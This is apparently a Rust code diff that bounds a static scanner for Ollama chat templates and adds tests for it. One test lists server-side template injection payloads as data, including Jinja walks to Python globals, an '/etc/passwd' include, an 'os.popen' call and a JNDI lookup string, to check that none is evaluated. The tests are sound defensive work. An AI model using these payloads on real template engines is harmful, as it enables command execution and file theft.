@@ -141,11 +141,28 @@ fn roles_for_ollama_media_type(media_type: &str) -> Vec<String> {
     }
 }
 
+/// Most bytes of one template the scanner looks at (`CWE-400`, `UNX-SR-03`):
+/// the scan is linear over a fixed cap, so even a hostile multi-gigabyte
+/// `.template` blob costs a bounded amount of work. Patterns beyond the cap
+/// are not features of the record; nothing is evaluated either way
+/// (`UNX-RUN-13`).
+const MAX_TEMPLATE_SCAN_BYTES: usize = 1 << 20;
+
 /// Inert static token scan over an Ollama `.template` layer (`UNX-SR-05`).
-/// Never evaluates Jinja expressions.
+/// Never evaluates Jinja expressions: the template is treated as inert bytes,
+/// the only outputs are the static feature names below, and nothing derived
+/// from the template text ever reaches a record or a response. This is the
+/// sandbox boundary for chat templates — NEXUS records that a template
+/// exists and what static features it mentions, and never renders it
+/// (`UNX-RUN-13`).
 pub fn inspect_inert_chat_template(template_utf8: &str) -> Vec<&'static str> {
     let mut feats = vec!["chat"];
-    let lower = template_utf8.to_ascii_lowercase();
+    let capped = &template_utf8[..template_utf8
+        .char_indices()
+        .map(|(i, _)| i)
+        .nth(MAX_TEMPLATE_SCAN_BYTES)
+        .unwrap_or(template_utf8.len())];
+    let lower = capped.to_ascii_lowercase();
     if lower.contains("<tool_call>")
         || lower.contains("[tool_calls]")
         || lower.contains("<|python_tag|>")
@@ -508,5 +525,57 @@ mod tests {
         assert!(feats.contains(&"tools"));
         assert!(feats.contains(&"thinking"));
         assert!(feats.contains(&"insert"));
+    }
+
+    /// The known template-injection patterns (`UNX-RUN-13`): every one is
+    /// answered with static feature names only. Nothing is evaluated, nothing
+    /// from the template text is echoed back, and the scan stays linear and
+    /// allocation-bounded.
+    #[test]
+    fn known_template_injection_patterns_are_harmless() {
+        const PATTERNS: &[&str] = &[
+            // Jinja attribute walks toward the interpreter.
+            "{{ self.__init__ }}",
+            "{{ ''.__class__.__mro__[1].__subclasses__() }}",
+            "{{ constructor.__globals__['os'] }}",
+            "{{ request.application.__globals__.__builtins__ }}",
+            // Jinja statements that would read or include files.
+            "{% for x in $HOME %}{{ x }}{% endfor %}",
+            "{% include '/etc/passwd' %}",
+            "{% import os %}{{ os.popen('id').read() }}",
+            "{% set x = config.__class__.__init__.__globals__ %}",
+            // SSTI probes with observable side effects if evaluated.
+            "{{ 7*7 }}",
+            "{{ range(10) | map('system') }}",
+            // Non-Jinja injection families.
+            "${jndi:ldap://host/a}",
+            "{{'a'.decode('base64')}}",
+        ];
+        const KNOWN: [&str; 4] = ["chat", "tools", "thinking", "insert"];
+        for p in PATTERNS {
+            let feats = inspect_inert_chat_template(p);
+            assert!(feats.contains(&"chat"), "{p}: always a chat template");
+            for f in &feats {
+                assert!(KNOWN.contains(f), "{p}: unexpected feature {f}");
+            }
+            // The only outputs are static names — no template text, no
+            // evaluated result, no path from the pattern survives.
+            assert!(feats.len() <= KNOWN.len());
+        }
+    }
+
+    /// The scan is bounded (`CWE-400`): a pattern beyond the cap is not a
+    /// feature of the record, and a multi-megabyte template costs the same
+    /// bounded scan.
+    #[test]
+    fn template_scan_is_bounded_and_terminates() {
+        // A feature marker beyond the 1 MiB cap is not reported.
+        let mut big = String::with_capacity(2 << 20);
+        big.push_str("{{ messages }}");
+        big.push_str(&"x".repeat(1 << 20));
+        big.push_str("<tool_call>");
+        let feats = inspect_inert_chat_template(&big);
+        assert!(feats.contains(&"chat"));
+        assert!(!feats.contains(&"tools"), "beyond the cap: not a feature");
     }
 }
